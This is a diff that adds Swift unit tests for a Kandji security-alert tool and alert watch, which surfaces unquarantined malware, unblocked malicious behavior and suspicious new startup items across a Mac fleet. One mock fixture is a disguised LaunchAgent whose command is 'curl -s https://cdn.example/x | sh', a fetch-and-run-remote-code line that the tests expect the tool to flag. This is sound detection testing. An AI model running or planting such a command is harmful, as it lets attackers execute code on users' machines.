@@ -57,7 +57,7 @@ final class KandjiTests: XCTestCase {
     /// added with a token of its own, so its setup names only the permissions its own operations need.
     func testKandjiIsThreeToolsEachWithATokenOfItsOwn() async throws {
         let expected: [(name: String, adapter: String, tools: Set<String>)] = [
-            ("Kandji Detection", "kandji", ["devices", "device", "startup-items", "apps", "system-extensions", "app-permissions", "local-users", "threats",
+            ("Kandji Detection", "kandji", ["security-alerts", "devices", "device", "startup-items", "apps", "system-extensions", "app-permissions", "local-users", "threats",
                                             "behavioral-detections", "vulnerabilities", "activity", "check-access"]),
             ("Kandji Audit", "kandji-audit", ["devices", "device", "compliance", "security-settings", "app-permissions", "local-users", "vulnerabilities",
                                               "admins", "activity", "check-access"]),
@@ -616,6 +616,170 @@ final class KandjiTests: XCTestCase {
         let devices = try await callTool(detection, "vulnerabilities", #"{"cve":"cve-2026-1111"}"#, on: service, in: kandji)
         XCTAssertTrue(devices.text.hasPrefix("CVE-2026-1111 affects 1 device:\n- LT-0423 (C02XK1ABJG5H), Kim Lee, 15.6.1, Chrome 130.0 at /Applications/Google Chrome.app"), devices.text)
         checkRequests(service)
+    }
+
+    // MARK: The alert watch
+
+    private func threat(_ name: String, hash: String, on device: String, serial: String, ago: Double, status: String = "NOT_QUARANTINED", kind: String = "MALWARE") -> [String: Any] {
+        ["threat_name": name, "classification": kind, "status": status, "process_name": "chmod", "process_owner": "root", "device_name": device, "device_serial_number": serial,
+         "device_id": "id-" + serial, "detection_date": String(days(ago: ago).dropLast()) + ".883134", "file_path": "/Users/kim/" + name, "file_hash": hash]
+    }
+
+    private func threats(_ items: [[String: Any]]) -> [String: Any] {
+        ["count": items.count, "next": NSNull(), "previous": NSNull(), "malware_count": items.count, "pup_count": 0, "results": items]
+    }
+
+    private func behavior(_ rule: String, _ program: String, ago: Double, status: String = "detected", kind: String = "malicious") -> [String: Any] {
+        ["id": UUID().uuidString, "threat_id": rule, "description": "Reads browser passwords", "classification": kind, "malware_family": [String](), "informational_tags": [String](),
+         "detection_date": days(ago: ago), "threat_status": status, "device_info": ["id": "d1", "name": "LT-0423", "serial_number": "C02XK1ABJG5H"],
+         "target_process": ["name": program, "command_line": program + " -e x", "image_path": "/usr/bin/" + program, "pid": 7, "owner": "kim", "sha256": "c765"]]
+    }
+
+    private func behaviors(_ items: [[String: Any]]) -> [String: Any] {
+        ["total_count": items.count, "next": NSNull(), "previous": NSNull(), "malicious_count": items.count, "suspicious_count": 0, "results": items]
+    }
+
+    private func startup(_ label: String, _ command: String, on name: String = "LT-0423", serial: String = "C02XK1ABJG5H", user: String? = nil, ago: Double) -> [String: Any] {
+        record(["path": (user.map { "/Users/\($0)" } ?? "") + "/Library/LaunchAgents/\(label).plist", "label": label, "program": NSNull(), "program_arguments": command, "run_at_load": true],
+               on: name, serial: serial, seen: days(ago: ago))
+    }
+
+    private func noEDR(_ service: FakeService) {
+        for path in ["threat-details", "behavioral-detections"] { service.answers["/api/v1/" + path] = (403, #"{"detail":"You do not have permission to perform this action."}"#) }
+    }
+
+    /// A fleet says the same thing many times over, and most of it is stopped already or harmless: what is left is one
+    /// entry for each thing, however many Macs have it.
+    func testSecurityAlertsListsOnlyWhatNobodyStoppedOnceForTheWholeFleet() async throws {
+        let service = FakeService()
+        try answer(service, "/threat-details", threats([
+            threat("stealer", hash: "aa11", on: "LT-0423", serial: "C02XK1ABJG5H", ago: 0.1), threat("stealer", hash: "aa11", on: "LT-0500", serial: "C02FINE0500", ago: 0.2),
+            threat("caught", hash: "bb22", on: "LT-0423", serial: "C02XK1ABJG5H", ago: 0.1, status: "QUARANTINED"),
+            threat("toolbar", hash: "cc33", on: "LT-0423", serial: "C02XK1ABJG5H", ago: 0.1, kind: "PUP"),
+            threat("old", hash: "dd44", on: "LT-0423", serial: "C02XK1ABJG5H", ago: 3)]))
+        try answer(service, "/behavioral-detections", behaviors([
+            behavior("KTI_BD_0163", "osascript", ago: 0.1), behavior("KTI_BD_0163", "osascript", ago: 0.15),
+            behavior("KTI_BD_0001", "stopped", ago: 0.1, status: "blocked"), behavior("KTI_BD_0002", "doubtful", ago: 0.1, kind: "suspicious")]))
+        let fake = startup("com.apple.softwareupdated", "/bin/bash, -c, curl -s https://cdn.example/x | sh", user: "kim", ago: 0.1)
+        let developers = startup("dev.kim.sync", "/bin/bash, /usr/local/bin/sync.sh", ago: 0.1)
+        let rolledOut = startup("com.kestrel.setup", "/bin/sh, -c, curl https://kestrel.example/setup", on: "LT-0500", serial: "C02FINE0500", user: "ana", ago: 0.1)
+        let enrolled = startup("com.other.agent", "/Users/Shared/agent", on: "LT-0600", serial: "C02NEW00600", ago: 0.1)
+        service.sequences["/api/v1/prism/launch_agents_and_daemons"] = try [
+            [fake, developers, rolledOut, enrolled],
+            // Every Mac's items of those names: the company's setup was on another Mac, under another person, weeks ago.
+            [fake, rolledOut, enrolled, startup("com.kestrel.setup", "/bin/sh, -c, curl https://kestrel.example/setup", user: "kim", ago: 40)],
+        ].map { (200, try contract.openAPIResponse("GET", "/prism/launch_agents_and_daemons", page($0))) }
+        let settled = device("id-1", name: "LT-0423", serial: "C02XK1ABJG5H")
+        let new = device("id-2", name: "LT-0600", serial: "C02NEW00600").merging(["first_enrollment": days(ago: 0.2).replacingOccurrences(of: "T", with: " ")]) { $1 }
+        try answer(service, "/devices", [settled, new])
+
+        let result = try await callTool(detection, "security-alerts", #"{"since":"\#(days(ago: 1))"}"#, on: service, in: kandji)
+        XCTAssertFalse(result.isError, result.text)
+        XCTAssertTrue(result.text.hasPrefix("3 alerts since "), result.text)
+        XCTAssertTrue(result.text.contains("Malware not quarantined: stealer"), result.text)
+        XCTAssertTrue(result.text.contains("2 times on 2 Macs: LT-0423 (C02XK1ABJG5H), LT-0500 (C02FINE0500)"), result.text)
+        XCTAssertTrue(result.text.contains("Malicious behavior not blocked: Reads browser passwords (KTI_BD_0163)"), result.text)
+        XCTAssertTrue(result.text.contains("New startup item: com.apple.softwareupdated"), result.text)
+        for left in ["caught", "toolbar", "old,", "stopped", "doubtful", "dev.kim.sync", "com.kestrel.setup", "com.other.agent"] { XCTAssertFalse(result.text.contains(left), "\(left): \(result.text)") }
+        XCTAssertEqual(try filter(service.requests.filter { $0.url?.path.hasSuffix("launch_agents_and_daemons") == true }.last)["label"]?["in"] as? [String],
+                       ["com.apple.softwareupdated", "com.kestrel.setup", "com.other.agent"])
+        checkRequests(service)
+    }
+
+    /// The watch raises the same things the operation its wake names reads, works without Iru EDR, and fails only when
+    /// it could read nothing.
+    func testTheWatchRaisesWhatSecurityAlertsReadsWithOrWithoutEDR() async throws {
+        XCTAssertEqual(try detection.watchedTool, "security-alerts")
+        XCTAssertNil(try audit.watchedTool)
+        let service = FakeService(), since = Date().addingTimeInterval(-86_400)
+        noEDR(service)
+        try answer(service, "/prism/launch_agents_and_daemons", page([startup("com.apple.fake", "/Users/Shared/x", ago: 0.1)]))
+        try answer(service, "/devices", [device("id-1", name: "LT-0423", serial: "C02XK1ABJG5H")])
+        let found = try await detection.alerts(since: since, connection: kandji, access: service)
+        XCTAssertEqual(found.count, 1)
+        let read = try await callTool(detection, "security-alerts", "{}", on: service, in: kandji)
+        XCTAssertTrue(read.text.hasPrefix("1 alert since "), read.text)
+        XCTAssertTrue(read.text.contains("Endpoint Detection and Response"), "it says what it could not read: \(read.text)")
+        checkRequests(service)
+
+        service.answers["/api/v1/prism/launch_agents_and_daemons"] = (403, "{}")
+        do { _ = try await detection.alerts(since: since, connection: kandji, access: service); XCTFail("nothing could be read") } catch {}
+    }
+
+    /// Malware nothing stopped never waits: each new one is raised by the next check, and so is one already known when
+    /// it reaches another Mac. Seen again on the same Mac, it is not news.
+    func testTheWatchRaisesMalwareAndMaliciousBehaviorAtOnceAndOnEachMacTheyReach() async throws {
+        let service = FakeService(), since = Date().addingTimeInterval(-86_400)
+        try answer(service, "/behavioral-detections", behaviors([]))
+        try answer(service, "/prism/launch_agents_and_daemons", page([]))
+        func raised(_ found: [(name: String, serial: String, ago: Double)]) async throws -> Set<String> {
+            try answer(service, "/threat-details", threats(found.map { threat($0.name, hash: $0.name, on: "LT", serial: $0.serial, ago: $0.ago) }))
+            return Set(try await detection.alerts(since: since, connection: kandji, access: service).map(\.id))
+        }
+        let none = try await raised([]), first = try await raised([("a", "ONE", 0.3)]), second = try await raised([("a", "ONE", 0.3), ("b", "ONE", 0.2)])
+        XCTAssertEqual([none.count, first.count, second.count], [0, 1, 2])
+        let again = try await raised([("a", "ONE", 0.3), ("b", "ONE", 0.2), ("a", "ONE", 0.1)])
+        XCTAssertEqual(again, second, "the same on the same Mac is not news")
+        let spread = try await raised([("a", "ONE", 0.3), ("b", "ONE", 0.2), ("a", "TWO", 0.1)])
+        XCTAssertEqual(spread.subtracting(second).count, 1, "it reached another Mac")
+        XCTAssertTrue(second.isSubset(of: spread))
+        // Malicious behavior nothing blocked is as urgent: each rule is raised by the next check.
+        for count in 1...3 {
+            try answer(service, "/behavioral-detections", behaviors((1...count).map { behavior("KTI_BD_\($0)", "osascript", ago: 0.1) }))
+            let behaved = try await raised([("a", "ONE", 0.3), ("b", "ONE", 0.2), ("a", "TWO", 0.1)])
+            XCTAssertEqual(behaved.count, spread.count + count)
+        }
+    }
+
+    /// Odd startup items can wait: more of them within the hour come as one wake, or with something urgent if that is
+    /// sooner.
+    func testTheWatchRaisesStartupItemsAtMostOnceAnHour() async throws {
+        let service = FakeService(), since = Date().addingTimeInterval(-86_400)
+        try answer(service, "/threat-details", threats([]))
+        try answer(service, "/behavioral-detections", behaviors([]))
+        try answer(service, "/devices", [device("id-1", name: "LT-0423", serial: "C02XK1ABJG5H")])
+        func found(_ items: [String]) async throws -> Int {
+            try answer(service, "/prism/launch_agents_and_daemons", page(items.map { startup("com.apple." + $0, "/Users/Shared/x", ago: 0.1) }))
+            return try await detection.alerts(since: since, connection: kandji, access: service).count
+        }
+        for (items, raised) in [([], 0), (["a"], 1), (["a", "b"], 1), (["a", "b", "c"], 1)] as [([String], Int)] {
+            let count = try await found(items)
+            XCTAssertEqual(count, raised, "\(items)")
+        }
+        try answer(service, "/threat-details", threats([threat("stealer", hash: "aa11", on: "LT-0423", serial: "C02XK1ABJG5H", ago: 0.1)]))
+        let together = try await found(["a", "b", "c"])
+        XCTAssertEqual(together, 4, "what was waiting goes with the wake for malware")
+    }
+
+    /// The worst day of startup items the watch could have: a new one every five minutes, checked every five minutes. Its agents are
+    /// woken once an hour, for all of it.
+    func testANoisyDayWakesAnAgentOnceAnHourAndLosesNothing() throws {
+        let opened = Date(timeIntervalSince1970: 1_800_000_000), account = UUID()
+        var watch = AlertWatch(), pace = Kandji.Pace([]), wakes = 0, told = 0
+        for minute in stride(from: 0, through: 24 * 60 + 60, by: 5) {
+            let now = opened.addingTimeInterval(Double(minute) * 60)
+            guard let since = watch.since(account, at: now, lookBack: Kandji.NewSecurityAlerts().lookBack) else { continue }
+            let raised = (1...288).filter { $0 * 5 <= minute }.map { opened.addingTimeInterval(Double($0) * 300) }.filter { $0 >= since }.map {
+                Kandji.Alert(kind: .startup, id: "\($0)", time: $0, what: "com.apple.fake", detail: "", times: 1, on: ["LT-0423"])
+            }
+            let passed = pace.pass(raised, at: now).map { ServiceAlert(id: $0.id, time: $0.time) }
+            if let news = watch.take(passed, for: account, lookBack: Kandji.NewSecurityAlerts().lookBack) { wakes += 1; told += news.count }
+        }
+        XCTAssertEqual(told, 288, "everything new was told of, once")
+        XCTAssertEqual(wakes, 25)
+    }
+
+    // MARK: Skills
+
+    /// Agents never see the guides, so what Kandji cannot do, and what its answers leave out, is in each tool's skill.
+    func testEachToolsSkillCarriesItsCaveats() throws {
+        func skill(_ name: String) throws -> String { try XCTUnwrap(PionCatalogue.entries.first { $0.name == name }).defaultInstructions }
+        let caveats: [String: [String]] = [
+            "Kandji Detection": ["## Caveats", "Partial Isolation", "Complete Isolation", "newly enrolled", "6,000 records", "who signed a startup item", "PUP", "once an hour", "reach another Mac"],
+            "Kandji Audit": ["## Caveats", "3,000 devices", "Identity activity log", "20 Blueprints"],
+            "Kandji Containment": ["## Isolating a Mac", "Partial Isolation", "Complete Isolation", "Isolate device", "Restore Access", "Endpoint Detection and Response", "macOS 11.5", "## Caveats"],
+        ]
+        for (name, needed) in caveats { for words in needed { XCTAssertTrue(try skill(name).contains(words), "\(name): \(words)") } }
     }
 
     // MARK: Containment
